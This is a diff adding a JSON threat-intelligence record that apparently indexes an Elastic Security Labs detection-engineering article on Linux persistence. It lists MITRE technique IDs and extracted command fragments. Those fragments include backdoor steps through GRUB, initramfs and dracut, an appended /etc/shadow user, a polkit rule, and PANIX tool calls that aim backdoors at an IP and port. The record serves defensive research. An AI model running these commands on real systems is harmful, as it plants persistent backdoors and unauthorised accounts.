@@ -1,0 +1,194 @@
+{
+ "id": "2025-02-27-elastic-labs-linux-detection-engineering-the-grand-finale-on-linux",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Linux Detection Engineering - The Grand Finale on Linux Persistence",
+ "url": "https://www.elastic.co/security-labs/threat-command/the-grand-finale-on-linux-persistence",
+ "published": "2025-02-27",
+ "summary": "By the end of this series, you'll have a robust knowledge of both common and rare Linux persistence techniques; and you'll understand how to effectively engineer detections for common and advanced adversary capabilities.",
+ "techniques": [
+  "T1542",
+  "T1053",
+  "T1543",
+  "T1574",
+  "T1546"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[*] Creating custom GRUB configuration file: $grub_custom_file\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat <<EOF > \"$grub_custom_file\"",
+   "program": "cat",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[*] Creating backdoor init script at: $init_script\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[*] Panix backdoor payload will execute after 10 seconds delay.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[+] Panix payload executed.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --grub --default --ip 192.168.1.100 --port 2014",
+   "program": "sudo",
+   "section": "Persistence through T1542 - Pre-OS Boot: GRUB Bootloader"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"Error: Could not determine trailer address using binwalk.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[*] Trailer address: $ADDRESS\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "dd if=initrd.img of=initrd.img-begin count=$ADDRESS bs=1 2>/dev/null || { echo \"Error: dd failed (begin)\"; exit 1; }",
+   "program": "dd",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "find . | sort | cpio -R 0:0 -o -H newc | gzip > ../../initrd.img-end",
+   "program": "find",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat initrd.img-begin initrd.img-end > initrd.img-new",
+   "program": "cat",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --initramfs --binwalk --username panix --password panix --snapshot yes",
+   "program": "sudo",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/initramfs.neg1v5",
+   "section": "Persistence through T1542 - Initramfs: Manual Modifications"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "mount -o remount,rw /sysroot 2>/dev/null || {",
+   "program": "mount",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[dracut] Could not remount /sysroot as RW. Exiting.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[dracut] User '${username}' already exists in /etc/shadow.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"${username}:${escaped_hash}:19000:0:99999:7:::\" >> /sysroot/etc/shadow",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"[dracut] Added '${username}' to /etc/shadow.\"",
+   "program": "echo",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --initramfs --dracut --username panix --password secret --snapshot yes",
+   "program": "sudo",
+   "section": "Persistence through T1542 - Initramfs: Modifying with Dracut"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat <<-EOF > /etc/polkit-1/localauthority/50-local.d/panix.pkla",
+   "program": "cat",
+   "section": "Persistence through T1543 - Create or Modify System Process: PolicyKit"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --polkit",
+   "program": "sudo",
+   "section": "Persistence through T1543 - Create or Modify System Process: PolicyKit"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --dbus --default --ip 192.168.1.100 --port 2016",
+   "program": "sudo",
+   "section": "Persistence through T1543 - Create or Modify System Process: D-Bus"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"$0: called with no interface\" 1>&2",
+   "program": "echo",
+   "section": "Persistence through T1546 - Event Triggered Execution:"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod +x \"$dispatcher_file\"",
+   "program": "chmod",
+   "section": "Persistence through T1546 - Event Triggered Execution:"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --network-manager --default --ip 192.168.1.100 --port 2017",
+   "program": "sudo",
+   "section": "Persistence through T1546 - Event Triggered Execution:"
+  }
+ ]
+}
